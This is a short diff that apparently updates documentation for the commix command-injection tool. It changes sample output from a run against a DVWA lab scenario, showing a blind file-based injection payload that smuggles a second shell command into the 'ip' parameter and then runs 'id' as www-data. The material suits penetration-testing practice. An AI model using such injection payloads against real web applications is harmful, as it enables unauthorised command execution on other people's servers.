@@ -1005,11 +1005,11 @@ python commix.py --url="http://commix-testbed/scenarios/ctf/dvwa_command_injecti
 of DVWA's own "high" security level filter):**
 
 ```text
-Identified the following injection point(s) with a total of 94 HTTP(S) requests:
+Identified the following injection point(s) with a total of 109 HTTP(S) requests:
 Parameter: ip (POST)
  * Technique: File-based
  * Type: Blind command injection
- * Payload: 127.0.0.1|echo RSFMOZ >/var/www/html/RSFMOZ.txt|:
+ * Payload: 127.0.0.1|printf WYVUXQ >/var/www/html/WYVUXQ.txt|cat>/dev/null||:
 [info] Executing operating system command: 'id'.
 Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 ```
